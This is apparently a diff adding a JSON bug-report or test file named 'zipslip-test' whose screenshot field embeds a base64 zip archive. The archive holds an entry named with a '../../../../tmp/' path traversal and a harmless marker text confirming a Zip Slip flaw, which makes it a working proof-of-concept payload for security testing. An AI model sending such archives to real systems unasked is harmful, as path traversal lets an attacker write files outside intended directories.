@@ -1,0 +1,15 @@
+{
+  "title": "zipslip-test",
+  "app": "test",
+  "version": "1",
+  "screenshots": [
+    {
+      "caption": "test",
+      "url": "data:application/zip;base64,UEsDBBQAAAAAAMEqlV3NNrehRgAAAEYAAAAhAAAALi4vLi4vLi4vLi4vdG1wL3ppcHNsaXBfcHJvb2YudHh0SWYgdGhpcyBmaWxlIGV4aXN0cyBvdXRzaWRlIHRoZSBleHRyYWN0aW9uIGRpciwgWmlwIFNsaXAgaXMgY29uZmlybWVkLlBLAQIUAxQAAAAAAMEqlV3NNrehRgAAAEYAAAAhAAAAAAAAAAAAAACAAQAAAAAuLi8uLi8uLi8uLi90bXAvemlwc2xpcF9wcm9vZi50eHRQSwUGAAAAAAEAAQBPAAAAhQAAAAAA",
+      "name": "zipslip.zip",
+      "content": ""
+    }
+  ],
+  "severity": "Medium",
+  "authorUsername": "Test_Sarthak"
+}
